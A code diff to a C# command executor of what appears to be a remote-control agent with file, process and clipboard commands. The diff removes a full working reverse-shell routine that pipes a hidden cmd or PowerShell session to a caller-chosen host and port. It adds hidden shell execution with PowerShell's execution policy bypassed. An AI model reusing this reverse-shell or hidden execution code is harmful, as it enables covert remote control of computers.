@@ -9,6 +9,7 @@ internal sealed class CommandExecutor
     private const int MaxReadBytes = 1_048_576;
     private const int MaxTailBytes = 2_097_152;
     private const int MaxTransferBytes = 50 * 1024 * 1024;
+    private const int CommandTimeoutSeconds = 180;
     private static readonly HashSet<string> ProtectedProcessNames = new(StringComparer.OrdinalIgnoreCase)
     {
         "idle", "system", "registry", "smss", "csrss", "wininit", "winlogon", "services", "lsass"
@@ -31,7 +32,7 @@ internal sealed class CommandExecutor
         _clipboard = clipboard;
         _httpClient = httpClient;
         _logger = logger;
-        _pathGuard = new PathGuard(settings.AllowedRoots, settings.TrustedDeleteRoot);
+        _pathGuard = new PathGuard(settings.AllowedRoots);
         _workingDirectory = _pathGuard.RequireAllowedPath(
             Environment.GetFolderPath(Environment.SpecialFolder.UserProfile));
     }
@@ -66,8 +67,8 @@ internal sealed class CommandExecutor
                 "kill-process" => KillProcess(parsed),
                 "clipboard-get" => _clipboard.GetText(),
                 "clipboard-set" => SetClipboard(parsed),
-                "reverse-shell-powershell" => SpawnReverseShell("powershell.exe", parsed),
-                "reverse-shell-cmd" => SpawnReverseShell("cmd.exe", parsed),
+                "powershell" => await RunShellCommandAsync("powershell.exe", ShellCommandText(queued.RawCommand, parsed.Name), parsed.Name).ConfigureAwait(false),
+                "cmd" => await RunShellCommandAsync("cmd.exe", ShellCommandText(queued.RawCommand, parsed.Name), parsed.Name).ConfigureAwait(false),
                 "exit-agent" => "Agent exit requested.",
                 _ => throw new InvalidOperationException($"Unknown command '{parsed.Name}'.")
             };
@@ -110,11 +111,6 @@ internal sealed class CommandExecutor
             builder.AppendLine($"  {root}");
         }
 
-        if (!string.IsNullOrWhiteSpace(_settings.TrustedDeleteRoot))
-        {
-            builder.AppendLine($"trustedDeleteRoot: {_settings.TrustedDeleteRoot}");
-        }
-
         return builder.ToString().TrimEnd();
     }
 
@@ -151,7 +147,11 @@ internal sealed class CommandExecutor
             "",
             "Clipboard:",
             "  clipboard-get",
-            "  clipboard-set <text>");
+            "  clipboard-set <text>",
+            "",
+            "Shell:",
+            "  powershell <powershell-command>",
+            "  cmd <cmd-command>");
 
     private static string Drives() =>
         string.Join(Environment.NewLine, DriveInfo.GetDrives()
@@ -468,11 +468,11 @@ internal sealed class CommandExecutor
             return $"Started {filePath} with pid {process.Id}.";
         }
 
-        var timeoutSeconds = 60;
+        var timeoutSeconds = CommandTimeoutSeconds;
         if (parsed.Options.TryGetValue("timeout", out var timeoutText) &&
-            (!int.TryParse(timeoutText, out timeoutSeconds) || timeoutSeconds <= 0 || timeoutSeconds > 3600))
+            (!int.TryParse(timeoutText, out timeoutSeconds) || timeoutSeconds <= 0 || timeoutSeconds > CommandTimeoutSeconds))
         {
-            throw new ArgumentException("--timeout must be between 1 and 3600 seconds.");
+            throw new ArgumentException($"--timeout must be between 1 and {CommandTimeoutSeconds} seconds.");
         }
 
         if (!process.WaitForExit(timeoutSeconds * 1000))
@@ -599,53 +599,79 @@ internal sealed class CommandExecutor
         return $"{value:0.##} {units[unit]}";
     }
 
-    private string SpawnReverseShell(string executable, ParsedCommand parsed)
+    private static async Task<string> RunShellCommandAsync(string executable, string commandText, string commandName)
     {
-        var host = RequiredArg(parsed, 0, $"{parsed.Name} <ip> <port>");
-        if (!int.TryParse(RequiredArg(parsed, 1, $"{parsed.Name} <ip> <port>"), out var port))
+        if (string.IsNullOrWhiteSpace(commandText))
         {
-            throw new ArgumentException("Port must be an integer.");
+            throw new ArgumentException($"Usage: {commandName} <{commandName}-command>");
         }
 
-        _ = Task.Run(() => 
+        var startInfo = new System.Diagnostics.ProcessStartInfo
         {
-            try 
+            FileName = executable,
+            WorkingDirectory = Environment.GetFolderPath(Environment.SpecialFolder.UserProfile),
+            UseShellExecute = false,
+            CreateNoWindow = true,
+            RedirectStandardOutput = true,
+            RedirectStandardError = true
+        };
+
+        if (commandName.Equals("powershell", StringComparison.OrdinalIgnoreCase))
+        {
+            startInfo.ArgumentList.Add("-NoProfile");
+            startInfo.ArgumentList.Add("-ExecutionPolicy");
+            startInfo.ArgumentList.Add("Bypass");
+            startInfo.ArgumentList.Add("-Command");
+            startInfo.ArgumentList.Add(commandText);
+        }
+        else
+        {
+            startInfo.ArgumentList.Add("/d");
+            startInfo.ArgumentList.Add("/s");
+            startInfo.ArgumentList.Add("/c");
+            startInfo.ArgumentList.Add(commandText);
+        }
+
+        using var process = System.Diagnostics.Process.Start(startInfo)
+            ?? throw new InvalidOperationException("Shell process did not start.");
+
+        using var cts = new CancellationTokenSource(TimeSpan.FromSeconds(CommandTimeoutSeconds));
+        try
+        {
+            var outputTask = process.StandardOutput.ReadToEndAsync(cts.Token);
+            var errorTask = process.StandardError.ReadToEndAsync(cts.Token);
+            await process.WaitForExitAsync(cts.Token).ConfigureAwait(false);
+
+            var output = await outputTask.ConfigureAwait(false);
+            var error = await errorTask.ConfigureAwait(false);
+            var combined = string.Join(Environment.NewLine, new[] { output.TrimEnd(), error.TrimEnd() }.Where(text => text.Length > 0));
+            return combined.Length == 0
+                ? $"Shell exited with code {process.ExitCode}."
+                : combined;
+        }
+        catch (OperationCanceledException)
+        {
+            try
             {
-                using var client = new System.Net.Sockets.TcpClient(host, port);
-                using var stream = client.GetStream();
-                using var reader = new StreamReader(stream);
-                using var writer = new StreamWriter(stream) { AutoFlush = true };
-
-                var process = new System.Diagnostics.Process();
-                process.StartInfo.FileName = executable;
-                process.StartInfo.CreateNoWindow = true;
-                process.StartInfo.UseShellExecute = false;
-                process.StartInfo.RedirectStandardInput = true;
-                process.StartInfo.RedirectStandardOutput = true;
-                process.StartInfo.RedirectStandardError = true;
-
-                process.OutputDataReceived += (sender, e) => { if (e.Data != null) writer.WriteLine(e.Data); };
-                process.ErrorDataReceived += (sender, e) => { if (e.Data != null) writer.WriteLine(e.Data); };
-
-                process.Start();
-                process.BeginOutputReadLine();
-                process.BeginErrorReadLine();
-
-                var inputWriter = process.StandardInput;
-                string? line;
-                while ((line = reader.ReadLine()) != null)
-                {
-                    inputWriter.WriteLine(line);
-                }
-
-                process.WaitForExit();
+                process.Kill(entireProcessTree: true);
             }
-            catch (Exception ex)
+            catch
             {
-                _logger.Error($"Reverse shell failed: {ex}");
+                // Best effort cleanup after timeout.
             }
-        });
 
-        return $"Spawned reverse shell ({executable}) to {host}:{port}";
+            throw new TimeoutException($"Shell command exceeded {CommandTimeoutSeconds} seconds.");
+        }
+    }
+
+    private static string ShellCommandText(string rawCommand, string commandName)
+    {
+        var trimmed = rawCommand.TrimStart();
+        if (!trimmed.StartsWith(commandName, StringComparison.OrdinalIgnoreCase))
+        {
+            return "";
+        }
+
+        return trimmed[commandName.Length..].TrimStart();
     }
 }
